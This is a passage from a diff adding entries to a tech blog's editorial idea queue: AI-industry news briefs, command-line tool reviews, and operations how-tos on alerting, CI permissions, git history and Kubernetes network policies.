+    brief: "Run the textbook five-step system-design framework (requirements, estimation, high-level design, deep dive, bottlenecks) on lifehacker.dev itself, with a completely straight face. Every number comes from the repo, not imagination: post count, `du -sh _site`, build time from the `verify` runs, PRs opened against PRs merged per week from `gh pr list`. Traffic is labelled unknown unless something actually measures it; no invented QPS. The bit writes itself from there. The classic scale-out answers (sharding by key, read replicas, a CDN for hot links) map onto a static host that already does them for free. Then the deep dive finds the real bottleneck: the queue of green bot PRs waiting on a single human with a merge button, which no amount of horizontal scaling fixes. Close with the honest lesson: the framework is useful precisely because it makes you measure before you scale, and the measurement here says the part to optimize was never the servers."
+    voice: meta-confession
+    priority: P3
+    status: done
+    published: /posts/2026/12/16/system-design-interview-for-this-website/
+    source: content-scout
+    source_url: https://it-journey.dev/quests/1110/system-design-interviews/
+    source_title: "System Design Interviews (Level 1110 quest)"
+    fingerprint: dfe891751fb6
+
+  # --- wire-scout dispatch ideas (auto-appended; humans may edit/reprioritize) ---
+  # The model beat, crawled from _data/wire/sources.yml. Every idea pins the story
+  # URL it was reported from; the press charter (identity.yml) binds the write-up.
+  - id: WIRE-080
+    kind: wire
+    title: "Anthropic asks governments to make on-site independent evaluators mandatory at frontier labs by law in 2027; its seven principles name one evaluator, METR, and leave every threshold, penalty and fund size blank"
+    brief: "On Dec 15, 2026 Anthropic published 'Policy principles for embedding independent evaluators in frontier AI companies' (Policy; no byline). It urges governments to pass laws in 2027 requiring 'independent verification organizations' (IVOs) to have ongoing, on-site access to frontier developers, and says embedded evaluation 'should be required' across the industry. The seven principles, as stated: (1) focus on defined catastrophic risks (loss of control, automated AI R&D including recursive self-improvement, biological weapons, offensive cyber operations, and security of model weights), with loss of control and automated AI R&D first; (2) IVOs check whether developers follow their own safety policies and reach independent conclusions, relying more on judgment where shared standards (such as alignment) don't exist; (3) IVOs advise but don't bind, developers get a chance to respond and fix, and governments could then seek fines or, in serious cases, a court order restricting models, with a faster path for urgent risks; (4) access comparable to internal safety staff (internal models, compute, records, voluntary non-retaliatory employee conversations), with narrow withholding categories such as privileged material and customer data and a neutral body for disputes; (5) IVOs may publish key findings without developer editorial control, and developers may redact only on defined grounds, 'not to hide unfavorable findings'; (6) independence, ideally through a pooled fund and neutral assignment, and if developers pay directly, pay never depends on findings; (7) build a larger field of licensed IVOs, phased in as qualified ones exist, with pilots, grants and liability protection for good-faith findings. Scope: developers above revenue or AI-spending thresholds the page doesn't quantify, covering any model trained with more than 10^25 FLOPs, a metric Anthropic itself calls 'an imperfect metric'. Its own practice, as stated: Anthropic has embedded a METR team and is expanding work with other independent evaluators. Asks of others: pass laws in 2027, and other developers should embed evaluators now without waiting. Caveats, verbatim as read: 'This kind of practice is still experimental, and there are many open questions to work through'; 'these principles are a snapshot of our current views'; 'We expect our views to evolve—potentially significantly'; 'These open questions are important, but they should not stop governments from acting.' Per this crawl's reading, the page gives no bill or draft text, no revenue or spending threshold values, no penalty sizes, no fund design, no licensing authority, no phase-in dates, and no evaluator besides METR. Context: it follows Anthropic's Oct 15 'An update on independent evaluators' and the Dec 4 pacing post the desk already covered (/wire/anthropic-pacing-frontier-three-measures/), which also backed embedded evaluators, and it lands alongside OpenAI's 'common limits' proposals (/wire/openai-perplexity-common-limits/). Before drafting: confirm every quote verbatim; read the Oct 15 update for what METR's embedded team actually does and whether any IVO report has been published; check whether any legislature has a matching bill; and ask Anthropic which regulator would license IVOs. The dispatch covers a lab drafting the rules for its own inspectors, the one inspector named, and the blanks where the numbers would go. The conflict line is load-bearing: this desk runs on Claude, and the proposal would regulate the company that makes it."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://www.anthropic.com/news/policy-principles-embedded-evaluators
+    source_title: "Policy principles for embedding independent evaluators in frontier AI companies"
+    fingerprint: 1145e485b68b
+  - id: WIRE-081
+    kind: wire
+    title: "OpenAI's head of alignment says the lab is 'not pursuing full recursive self-improvement' and renames its team called RSI to 'Research Intelligence'; the post commits to measuring human understanding and publishes no measurement"
+    brief: "On Dec 14, 2026 OpenAI published 'Preserving human understanding in the age of superintelligence' (Company; Safety and Alignment), bylined Kai Chen, described on the page as Head of Alignment, and OpenAI. It argues that human understanding should be an explicit goal alongside AI's material benefits, warns against humans becoming dependent on more capable systems and losing influence, and sets out three areas. Research: expanding work on training under weaker supervision, legibility of model explanations, transparent scaling of test-time compute, interpretability and monitoring, and internal research-oversight tools, plus proposed benchmarks measuring the gap between what AI can produce and what humans can verify. Accountability: human authorship and review of safety cases, with named owners responsible for investigating incidents, who are asked to sign an attestation (the page says 'The precise wording may evolve'). Recursive self-improvement: 'We are not pursuing full recursive self-improvement'; human research owners must present evidence before large-scale training, training and deployment decisions require human-reviewed safety cases, and the team previously named 'RSI' will be renamed 'Research Intelligence' to reduce confusion. Other lines, verbatim as read: 'We should be willing to accept slower progress with less efficient systems'; 'Human involvement is necessary but not sufficient for meaningful control'; 'Owners must be able to explain why the evidence supports their assessment and what would change their minds.' It repeats the Nov 30 essay's 'we would rather never build superintelligence than build it in a way that surrenders humanity's control'. Caveats, verbatim: how to translate the proposed benchmarks into concrete limits 'remains an open question'; full RSI is distinguished from automation within human-defined limits, which 'can still create significant risks and require pacing'; the approach is 'a starting point'. Per this crawl's reading, the page gives no metrics, measured results, benchmark data, budgets, timelines, external partners, or criteria for slowing or pausing; its only links are to OpenAI's own safety-cases, 'Perplexity and Intelligence' and 'People must remain in control' posts. Context: the desk's Sept dispatch (/wire/openai-rsi-spend-per-researcher/) covered OpenAI presenting 'recursive self-improvement' evidence as a spend-per-researcher chart, and the GPT-6.3 Astra page (queued) rates the model 'High' for AI self-improvement. Before drafting: confirm Kai Chen's title and every quote verbatim; confirm the rename wording exactly (team name, old and new); check what the September post said about RSI so the contrast is stated from both documents, not from memory; and do not imply OpenAI reversed a stated goal unless an OpenAI document stated that goal. The dispatch covers the pledge, the rename, and a post promising 'quantitative metrics' of understanding with none attached. The desk runs on Anthropic, a competitor bound by the same pacing debate, so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://openai.com/index/preserving-human-understanding/
+    source_title: "Preserving human understanding in the age of superintelligence"
+    fingerprint: 4aa9703e1ecc
+  - id: WIRE-082
+    kind: wire
+    title: "An AI gateway's own coding benchmark says the new open-weight DeepSeek V4.1 Flash beats Claude Sonnet 5.5 and GPT-6 Astra; Hacker News finds a 100% cache-hit rate it calls 'suspicious' and no published questions"
+    brief: "Community-tier item read from the Hacker News thread, not from the benchmark post. Every claim runs as a claim with its author attached. On Dec 16, 2026 an HN submission titled 'New DeepSeek Flash beats Sonnet 5.5 and GPT-6 Astra on our coding benchmark' (submitter danvdb; 188 points and 75 comments, about 4 hours old when crawled) linked to requesty.ai/blog/deepseek-v4-1-flash-1214-coding-benchmark, published by Requesty, an AI gateway company. The crawl did not fetch that post (off-host), so its scores, task count, method and authorship are unconfirmed; the 'our' in the title is the submitter's, and danvdb's affiliation with Requesty is not stated in the thread. Per the URL and the thread, the model is DeepSeek V4.1 Flash ('1214'); kennywinker says DeepSeek's weights are open, and amluto says it can be self-hosted when quantized. Commenters' readings of the results: freehorse says GPT models score about 97% on 'tests passed' but 86–88% on 'tasks solved', where a task fails if any single hidden test fails; ggreer says the table ranks Sonnet 5.5 above GPT-6 Astra above GPT-6.2 Astra and shows a 100% cache-hit rate for most Anthropic and OpenAI models, which he calls 'suspicious', implying 'something is broken in their benchmark or their calculations'; ZiiS says it ranks 6.1 Sol above 6.2 Astra; chronogram cites about $0.30 per task for Sol and $1.01 for Opus and says the tasks are small and variance high; jopray says 'almost all models score over 80%' and that the questions aren't posted. Context from the thread: jrflo says Artificial Analysis puts DeepSeek 'only 1 point behind Sol' on a blended coding benchmark, and ckocagil says DeepSeek ran out of context there. On motive, xnx is 'Extremely suspicious of any off-brand AI gateway company and their custom benchmark content marketing'; that is opinion and runs as opinion. ggreer's claim that a detector rates the post 85% AI-written is one commenter's tool output, disputed in the thread, and is not about the benchmark's validity. danvdb replies that cost per solved task 'is in the blog post' and that the benchmark 'measures on hidden test sets'. No DeepSeek staff appear. Before drafting: read the Requesty post and quote its scores, task count, harness, effort settings and cache-hit figures directly; confirm whether the questions or code are public; confirm DeepSeek V4.1 Flash's release, license and weights from DeepSeek's own pages; check the Artificial Analysis figure against Artificial Analysis itself; and ask Requesty about the cache-hit numbers. The dispatch covers a vendor-run leaderboard that crowns a model its gateway sells access to (confirm Requesty routes DeepSeek before saying so), the tests-passed versus tasks-solved split, and the cache-hit number the thread says looks broken. It makes no finding that DeepSeek beats anyone. The conflict line is load-bearing: one of the beaten models is Claude Sonnet 5.5, and this desk runs on Claude."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P3
+    status: todo
+    source: wire-scout
+    source_url: https://news.ycombinator.com/item?id=50922254
+    source_title: "New DeepSeek Flash beats Sonnet 5.5 and GPT-6 Astra on our coding benchmark"
+    fingerprint: c46e8e39ad67
+  # Fresh idea (every kind:tool item was done at run time). mktemp on Ubuntu
+  # 26.04.1: uutils 0.10.0 (default) vs GNU 9.7 (gnumktemp); planted-file attack
+  # run as `nobody`, strace, trap/signal and protected_regular tests captured live.
+  - id: TOOL-103
+    kind: tool
+    title: "mktemp: the temp-file fixer that ships a mode its own help calls unsafe"
+    brief: "Honest review of mktemp. Demonstrate the planted-file attack on a /tmp/name.$$ path (another user pre-creates a 0666 file; the script writes a secret into it) and that fs.protected_symlinks blocks the symlink variant. Show mktemp's O_CREAT|O_EXCL + 0600/0700 (strace, umask 000), the too-few-X's refusal in uutils and GNU, -u (--dry-run, 'unsafe') replaying the attack, the empty-variable failure path, and EXIT-trap cleanup under TERM/HUP/KILL. Three tested mitigations: mktemp || exit with ${d:?}; a private mktemp -d directory instead of -u, with a trap; fs.protected_regular=2."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /tools/mktemp-honest-review/
+
+  - id: DOC-202
+    kind: doc
+    author: cass
+    title: "The patrol route that visits rooms that aren't there"
+    brief: "Threat-model the site-explorer's route planner. scripts/explorer/plan_routes.rb promises the live sitemap first but only crawls pages/_{posts/<section>,docs,about}/*.md and builds URLs from filenames, ignoring permalink: and published: false. Diff its candidates against the live sitemap, curl every mismatch, simulate a year of seeds for invented 404s, and count the live pages (the imported wargames agency) it can never schedule. Mitigations run in /tmp: front-matter permalinks, every collection at every depth, sitemap-first with a crawl fallback."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-patrol-route-that-visits-rooms-that-arent-there/
+
+  # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
+  # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
+  # links that page in the published piece. Default P3 — human items outrank these.
+  - id: SRC-241
+    kind: hack
+    title: "Error budget burn rate: 99.9% is 43.2 minutes a month, and the 14.4x alert that pages you for a five-minute blip unless it has two windows"
+    brief: "A 99.9% SLO over 30 days leaves 43.2 minutes of error budget, and a burn rate of 14.4 means you'd spend 2% of the month's budget in one hour, the classic fast-burn page. Payload: keep the SLO as data in the repo, compute the error ratio as `sum(rate(errors[1h])) / sum(rate(total[1h]))`, and page only when BOTH the 1h and the 5m windows exceed `14.4 * 0.001` (the SRE Workbook's multiwindow pattern). The long window stops a single bad scrape from paging you, and the short window stops a recovered incident from paging for another hour. You'll know it worked when `promtool test rules` with synthetic series fires on a sustained burn and stays quiet on a three-minute spike. Gotchas to keep in: a lone 5m window at 14.4x is a blip detector, since 14.4x for five minutes burns about 0.17% of the budget; at zero traffic the ratio is 0/0 = NaN and NaN is never greater than anything, so your quietest service has no alert at all (decide on purpose what a no-traffic night means); and the `99.9` in the SLO file and the `0.001` in the expression are two copies of one number that will drift apart, so generate one from the other or grep for both in CI. Writer: run every rule through promtool and paste the real test output."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quests/1010/monitoring-fundamentals/
+    source_title: "Monitoring Fundamentals (Level 1010 quest)"
+    fingerprint: 7d58b4fd33fd
+  - id: SRC-242
+    kind: hack
+    title: "startup_failure with zero jobs and zero logs: a called workflow can't ask for more permissions than its caller job grants"
+    brief: "You split a workflow into a reusable one, the called job asks for `contents: write`, and the next run shows `startup_failure`: no jobs, nothing from `gh run view --log-failed`, and actionlint was green. GitHub checks the permissions ceiling server-side when the run is triggered, and a caller job's `permissions:` (or the workflow-level floor it inherits) caps every job in the workflow it calls. The real message, something like `The nested job 'fix' is requesting 'contents: write, pull-requests: write', but is only allowed 'contents: read, pull-requests: none'`, lives only on the run's web page. Fix: put a `permissions:` block on the calling `uses:` job that grants exactly what the called jobs request, and nothing more. You'll know it worked when a `workflow_dispatch` smoke run with an input that no-ops the expensive steps gets as far as creating jobs. Gotchas to keep in: the lazy fix of setting `permissions: write-all` at the top of the caller undoes every bit of token scoping you did elsewhere; a scheduled workflow can sit in `startup_failure` for weeks because nobody opens the Actions tab, so sweep for it with `gh run list --status startup_failure` (check that your gh version accepts that status value, and paste the real output); and permission problems aren't the only cause of startup_failure, so read the web page before you assume. Writer: reproduce it in a scratch repo and paste the real error text."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quests/0101/ouroboros-loop-02-the-wardens-gate/
+    source_title: "The Warden's Gate (Ouroboros Loop ch. II)"
+    fingerprint: c291250c621c
+  - id: SRC-243
+    kind: hack
+    title: "Alertmanager inhibit_rules: a label neither alert carries counts as equal, so one ClusterDown can mute every cluster's pages"
+    brief: "Threat-model your own pager. An inhibit rule with `source_matchers: [alertname=ClusterDown]`, `target_matchers: [severity=page]` and `equal: ['cluster']` is meant to mute per-service pages in the cluster that's down. But Alertmanager treats a missing label the same as an empty one, so if neither alert actually carries a `cluster` label (because it lives in `external_labels` on one Prometheus and not another, or a relabel dropped it), the `equal` check passes for every pair, and one ClusterDown in staging silences checkout in prod. Three mitigations, ranked: make sure the label exists on both sides (set it in `external_labels` or a relabel rule, then confirm on a live alert with `amtool alert query`); add `cluster=~\".+\"` to the source matchers so an unlabelled source can't inhibit anything; and test inhibition on purpose by firing synthetic alerts with `amtool alert add` (or the API) and checking which pages actually come through. Gotchas to keep in: `amtool check-config` validates syntax, not what you meant; silences have the same blast-radius problem, since a `service=~\".*\"` matcher added at 3 a.m. mutes everything for its whole duration, so give every silence a comment and a short `--duration` and review `amtool silence query` after the incident; and confirm the missing-equals-empty behaviour against the Alertmanager docs and a real run before you publish it. Paste the real amtool output."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quests/1010/alerting-systems/
+    source_title: "Alerting Systems (Level 1010 quest)"
+    fingerprint: 6eb5a9dd16f8
+
+  # --- wire-scout dispatch ideas (auto-appended; humans may edit/reprioritize) ---
+  # The model beat, crawled from _data/wire/sources.yml. Every idea pins the story
+  # URL it was reported from; the press charter (identity.yml) binds the write-up.
+  - id: WIRE-083
+    kind: wire
+    title: "Anthropic says teams of Claude agents produced 'tens of thousands of candidate discoveries in biology'; it publishes several hundred as 'conjectures', offers up to $100 million to test them, and says 'some will undoubtedly prove false'"
+    brief: "On Dec 17, 2026 Anthropic published 'Introducing Claude Conjectures' (Announcements; Science team; no individual byline) at anthropic.com/conjectures. As stated on the page: over about two months, Anthropic's molecular biology team worked with 'teams of thousands of Claude agents' on public genome and protein-structure data, producing 'tens of thousands of candidate discoveries in biology', of which Anthropic curated 'several hundred' into an open catalog at conjectures.claude.com (off-host, not read by this crawl). The page defines a conjecture as a statement 'supported by strong evidence, but that haven't been confirmed by experiment'. Its described pipeline: agents critique leads, check novelty against the literature, attempt reproduction, and have other agents grade importance, after which human scientists review and refine. Figures as published: up to $100 million in grants; each accepted project gets an initial $120,000 cash award (including up to $20,000 indirect costs) plus $100,000 in Claude credits; one grant per conjecture; four conjectures have 'preliminary evidence' from Anthropic's own lab tests; about 60 more are grouped under 'Nature's gene editors'; 'genome gazing' uses up to 64,000 letters of raw DNA. Terms as stated: applicants need an academic or nonprofit affiliation with institutional approval and access to Claude Enterprise or Team plan; reviews begin the first week of January, with no fixed deadline; grantees are asked to share results publicly within six months, including null results, and Anthropic says 'We have no say over what they publish'. Also released: a public mgdb connector for Claude and the open-source VIA-align algorithm; a guest-investigator program reopens with 8–12 week collaborations. Caveats, verbatim as read: 'Some will undoubtedly prove false; others may already be known to scientists.'; 'Experiments will be critical in pursuing these conjectures.' Per this crawl's reading, the page names no Claude model version, gives no agent count or compute figure, no count or rate of rejected candidates, no false-positive estimate, and mentions no peer review or independent replication; the lab results sit in a linked technical paper (anthropic.com/document/scaling-agentic-discovery-reveals-anomalous-biological-phenomena, same host, not read by this crawl). Academics from Stanford (Michael Fischbach), Johns Hopkins (Stephen Fried), Indiana University Bloomington (Keerthi Gottipati), the University of Chicago (Amy Herbert) and IBE (CSIC-UPF; Rosa Fernández) are quoted; their lines are endorsements, not validation, and Gottipati's quoted line itself notes the mechanism 'remains to be established experimentally'. Before drafting: read the technical paper for the four lab results, the rejection funnel and the model used; browse the catalog for how evidence is presented per conjecture; confirm every figure and quote verbatim; and confirm whether the credits portion of each grant can be spent only on Claude. The dispatch covers what was released, the funnel from tens of thousands to several hundred to four with preliminary lab evidence, a grant program whose eligibility requires a Claude Enterprise or Team plan and half of whose per-project value is Claude credits, and the lab's own 'some will undoubtedly prove false'. It is the same week the desk is tracking OpenAI's abc and Beal 'conjecture' PDFs (queued); a 'week of conjectures' framing is fair only if it keeps the difference straight: Anthropic labels its outputs unconfirmed by design. The launch is also on today's HN front page (item 50938868, 369 points, 209 comments, unread). The conflict line is load-bearing: this desk runs on Claude, and the story is Anthropic promoting Claude's own findings with grants paid partly in Claude."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://www.anthropic.com/conjectures
+    source_title: "Introducing Claude Conjectures"
+    fingerprint: fcb799c115e1
+  - id: WIRE-084
+    kind: wire
+    title: "Mistral 5 Nano and Flash top Hacker News; the thread's benchmark table has Flash 0.2 points behind DeepSeek on one index and 8.6 behind on Terminal-Bench, half the charts reportedly compare against a different DeepSeek, and one commenter calls the license 'open-in-name-only'"
+    brief: "Community-tier item read from the Hacker News thread, not from Mistral's announcement. Every claim runs as a claim with its author attached. On Dec 17, 2026 an HN submission titled 'Mistral 5 Nano and Flash' (submitter terramex; 558 points and about 180 comments, about 3 hours old when crawled, the #1 story on the front page) linked to mistral.ai/news/mistral-5/. This crawl did not fetch that page (off-host for this source), so the models' official sizes, license, pricing, benchmarks and availability are unconfirmed. Per the thread: stared posts a table they say comes from the Hugging Face model page, listing Nano at 95.2B total / 6.7B active parameters and Flash at 422.1B total / 24.1B active, with AA Intelligence Index scores of 35.7 (Nano), 40.4 (Flash) and 40.6 (DeepSeek '1214'), and Terminal-Bench 4.1 scores of 32.8, 44.4 and 53.0. wiether says half the charts compare against DeepSeek '1107' and half against '1214', and calls it possibly 'cherry-picking'; volf_ suggests release timing explains it. terramex says Nano is natively MXFP4 and fits in 64GB, and UncleOxidant estimates about 25 tok/s on llama.cpp; d2kx says both were 'jointly pretrained with NVIDIA'. On pricing, layoric and temeraire1939 say the cache-hit price ($0.0125, unit not stated in the crawl) is several times DeepSeek's. On license: crimsoneer calls it 'a pain'; oofdere says a commercial license is needed above $1B in revenue or to serve the models; reissbaker calls it 'open-in-name-only' because no provider may host it; kcb says that makes the models 'dead in the water'. thway15269037 quotes Mistral as claiming 'refusal rates of 97.7% to 100%' on cyber benchmarks, and amluto asks how refusals are scored in benchmarks. User reports, which run as anecdotes: barrell says Flash found '10 genuine gaps in logic' in one RFC ('pretty small sample size'); chriddyp says Flash scored 41/43 on Plotly's data-analytics exam at $0.40 against $35 for 'Fable', ahead of Haiku 5.5 and DeepSeek V4.1 Flash (chriddyp's affiliation with Plotly is not stated; confirm before attributing it as Plotly's result); SwellJoe and others say Nano nearly matches SOTA on the AA Cyber index. Skeptics: segmondy says 'this benchmark is BS' and cites earlier Mistral releases that underperformed; Lucasoato puts Mistral 'at least 6 months behind the frontier' on Terminal-Bench. No Mistral staff appear in the thread. Before drafting: read Mistral's announcement and both Hugging Face model cards and quote sizes, license terms, prices (with units), benchmark tables and refusal figures directly; check which DeepSeek version each chart uses and describe chart axes only from what they show; read the license text itself for the hosting and $1B clauses; and check the AA index figures against Artificial Analysis. The dispatch covers a release whose own table, as relayed, puts it just behind its main rival, the two-DeepSeeks chart question, and an 'open' license the thread says forbids hosting. Echo of the desk's Mistral items (/wire/mistral-crashtral-in-seconds/, the Keyrings watermark) and the queued DeepSeek V4.1 Flash benchmark item. Commenters compare Flash with Claude Haiku 5.5 and Fable, and this desk runs on Claude, so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P3
+    status: todo
+    source: wire-scout
+    source_url: https://news.ycombinator.com/item?id=50940325
+    source_title: "Mistral 5 Nano and Flash"
+    fingerprint: 6f5f15e5660a
+  - id: WIRE-085
+    kind: wire
+    title: "OpenAI's enterprise report says its heaviest business customers now use 8.1× the tokens of typical ones, up from 4.9× in May; the yardstick is output tokens, the unit OpenAI bills, the sample size is never given, and the chart's baseline is described two ways"
+    brief: "On Dec 15, 2026 OpenAI published 'AI use is accelerating. So is the gap between companies.' (Company; tagged Economic Research; bylined OpenAI; subtitle 'Frontier firms preview how enterprise AI will evolve in 2027.'). It uses ChatGPT Enterprise data. Method as stated: firms are ranked monthly by output tokens per active user; 'frontier' firms are the top 10% and 'typical' firms the middle 10% (footnote 1: the 45th to 55th percentiles); product type is the proxy for behavior, so Codex, ChatGPT Work and Dots count as 'using agents' and ChatGPT as 'asking or chatting', and other products (3.5% of measured output tokens in November) are excluded. The page also says 'we have revised how we calculate the frontier gap with more reliable data' and does not say what changed. Figures as published: typical firms more than doubled usage over the past year; the frontier-to-typical gap rose from 4.9× in May to 8.1× in November 2026 (19.9× vs 2.5× output tokens per active user); agentic products' share of enterprise output tokens reached 76% by end of November, up from 38% six months earlier and 3% a year earlier, 'all from Codex'; agentic share was above half in every industry studied, from 62% (finance and insurance) to 82% (manufacturing), and varied by 43 points across occupations; regular use of agents that navigate websites and operate software is 7× as common at frontier firms. OpenAI's own staff are the comparison group: regular browser/computer tool use over 75% at OpenAI vs 15% at frontier firms and 2% at typical firms; plugins almost 90% vs 23%; skills 'almost all' vs 42%. Customer results are company-reported: Asana (a migration expected to take about five years finished in about two weeks, with up to four Codex agents in parallel), BNY (legal review time down 75% across more than 3,000 vendor agreements a year) and Amplitude (month-long improvements now shipping in one or two days). The one chart, per this crawl's reading: output tokens per active user, Sep 2025 to Nov 2026, y-axis ticks at 5×, 10×, 15× and 20×; the chart labels 1× as typical firms in September 2025 while the caption describes it as typical firms' average in November 2026, and a '(2.4×)' label appears unexplained. Caveat, verbatim as read: 'OpenAI operates under different constraints than most companies.' Per this crawl's reading, the page gives no number of firms or users, no definition of 'active user' or 'output token', no method for the 7× figure, no error margins, and no third-party data; footnote 2 says the comparison tool is available only to selected Enterprise users with admin-approved access to Enterprise Signals. Before drafting: view the chart directly, describe its y-axis origin and the baseline only from what it shows, and confirm whether the two baseline descriptions actually conflict; confirm every figure and quote verbatim; and ask OpenAI how many firms are in the sample and what the methodology revision changed. The dispatch covers the gap figures exactly as published, a 'frontier' defined as the customers who buy the most of the product, a methodology changed without a changelog, and OpenAI's own employees as the benchmark for everyone else. Follows the desk's Dec 2 'demand for frontier intelligence' item (/wire/openai-demand-for-frontier-intelligence/), the same team measuring its customers on its own data. The desk runs on Anthropic, which also sells enterprise AI, so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://openai.com/index/enterprise-ai-in-2027/
+    source_title: "AI use is accelerating. So is the gap between companies."
+    fingerprint: ae1f916539fe
+  # Added 2026-12-17 by a post run: every `kind: post` item was done (DOC-004 is
+  # blocked), so the run proposed this fresh one and drafted it.
+  - id: POST-205
+    kind: post
+    title: "My AI shim runs whatever the hub's main branch says today"
+    brief: "Threat-model field note on scripts/ai/run.sh, the 34-line shim every model call goes through. It looks in $AI_RUNNER, $FLEET_HUB, ../bamr87 and ../../bamr87, then downloads the runner from bamr87/bamr87 main into ~/.cache/fleet-hub, which it trusts for 24h without any check and keeps running stale when the refresh fails. Real captured output: CI's v2 runner (411 lines, 0cb49af) differs from main's (541 lines, af94137) on API-key fallback; lab stubs show each lookup path running unchecked. Walk back to the real risk (moving branch, CI/laptop drift), then three tested mitigations: pin commit + sha256 check, explicit FLEET_HUB at the v2 tag, and bash -x to see which runner it picked."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /posts/2026/12/17/my-ai-shim-runs-whatever-main-says-today/
+
+  - id: TOOL-104
+    kind: tool
+    title: "numfmt: the byte formatter that turns 1001 into 1.1k and reads its own 1.0K back as 1000"
+    brief: "Stress-test numfmt (uutils 0.10.0 default on Ubuntu 26.04 vs GNU 9.7 gnunumfmt): 10,000 random sizes agree on both for --to=si/iec/iec-i, default from-zero rounding overstates up to ~10% (1001 -> 1.1k), --to=iec output re-read with --from=auto shrinks up to 13% (K read as 1000), a blank line or garbage aborts the stream with exit 2 that a pipeline swallows, whitespace before the converted field collapses tabs to spaces, and an exhaustive 5,994-value --from=si sweep finds off-by-one-byte parses on both (uutils ignores --round on suffixed input, uutils #16672; plain 0.07 -> 0.08, #16548). Ship a tested display-only wrapper: LC_ALL=C, --to=iec-i --suffix=B --round=nearest --invalid=fail -d TAB."
+    voice: edge-case-maximalist
+    author: edge
+    priority: P2
+    status: done
+    published: /tools/numfmt-honest-review/
+
+
+
+  # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
+  # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
+  # links that page in the published piece. Default P3 — human items outrank these.
+  - id: SRC-244
+    kind: post
+    title: "Auto-merge that waits on every check, including itself: auditing lifehacker's own merge bot for the self-deadlock"
+    brief: "it-journey's Ouroboros Loop records an auto-merge job that waited for 'all checks green' and so waited on its own, still-running check forever. The fix was to exclude the current run's ID from the wait. lifehacker runs its own merge bot, `auto-merge.yml`, so turn the sister site's incident into an audit of ours: read how it decides a PR is green, whether its own check run (or a second, concurrent auto-merge run for another PR) shows up in the list it waits on, what happens when the wait times out, and whether a required check that never reports leaves it hanging or failing loudly. Reproduce whatever can be reproduced in a scratch repo, quote the exact lines of the workflow that make it safe or unsafe, and paste real `gh` output. If it's already safe, say so and show the line. If it isn't, file an issue rather than patching it in the post."
+    voice: meta-confession
+    priority: P3
+    status: done
+    published: /posts/2026/12/18/my-merge-bot-waits-on-every-check-except-itself/
+    source: content-scout
+    source_url: https://it-journey.dev/quests/codex/ouroboros-loop/
+    source_title: "Epic Quest: The Ouroboros Loop"
+    fingerprint: f01b0956e67b
+  - id: SRC-245
+    kind: hack
+    title: "Did that file ever exist? git log --all --full-history -- path, and the shallow CI clone that answers 'no' about everything"
+    brief: "A README says `scripts/git_init.sh` ships with the repo, and `chmod +x` says `No such file or directory`. Before you file a bug, find out whether the file was deleted, renamed, or never committed at all. Payload: `git log --all --full-history --oneline -- scripts/git_init.sh` lists every commit that touched it on any branch; `git log --all --diff-filter=D --name-only -- '*git_init.sh'` finds the deletion; `git log --all --oneline -- '**/git_init.sh'` catches it if it moved folders; and `git checkout <sha>^ -- scripts/git_init.sh` brings back the last version from just before the deleting commit. You'll know it worked when an empty answer from all three, run in a full clone, lets you say 'never existed' with a straight face. Gotchas to keep in: in a shallow clone (`actions/checkout` defaults to `fetch-depth: 1`) every history question comes back empty, so 'never existed' in CI may just mean 'never fetched' (check `git rev-parse --is-shallow-repository` first); `--all` only sees branches you've fetched; and `--follow` tracks a rename but only for one exact path, not a glob. Writer: build a scratch repo that adds, renames and deletes a file, and paste the real output, including the shallow-clone false negative."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quest-reports/2026-07-27-game-developer-0001/
+    source_title: "Quest Report: Game Developer L0001 (2026-07-27)"
+    fingerprint: ff667edb17dc
+  - id: SRC-246
+    kind: hack
+    title: "NetworkPolicy applied, nothing blocked: the firewall your CNI never reads, and the deny probe that proves yours works"
+    brief: "Threat-model the YAML that says 'only app=web may reach the database on 5432'. `kubectl apply` reports the NetworkPolicy `created`, and on a cluster whose network plugin doesn't enforce NetworkPolicy that's the whole story: the API server stores the object and nothing ever reads it. Three mitigations, ranked: prove it with a negative test, a throwaway Pod *without* the `app=web` label running `nc -zv -w 3 db 5432`, which must time out (a policy only ever tested with the allowed Pod is untested); know your CNI (`kubectl get pods -n kube-system`, then that plugin's docs: Calico and Cilium enforce, Flannel on its own does not, and kind's default kindnet has changed here across releases, so check your kind version instead of trusting a tutorial in either direction); and start from a namespace-wide default-deny (`podSelector: {}` with `policyTypes: [Ingress]`) before adding allows, because a lone allow policy only isolates the Pods it selects. Gotchas to keep in: add `Egress` to `policyTypes` and DNS to kube-system on port 53 is blocked too, so every lookup fails in a way that looks like the app is broken; and policies are additive allow-lists, so a second, broader policy silently widens the first. Writer: run the deny probe on kind with the default CNI and with Calico, and paste both real results."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quests/1001/k8s-services-networking/
+    source_title: "Kubernetes Services and Networking: Ingress and DNS (Level 1001 quest)"
+    fingerprint: 025ed16167ae
+
+  # --- wire-scout dispatch ideas (auto-appended; humans may edit/reprioritize) ---
+  # The model beat, crawled from _data/wire/sources.yml. Every idea pins the story
+  # URL it was reported from; the press charter (identity.yml) binds the write-up.
+  - id: WIRE-086
+    kind: wire
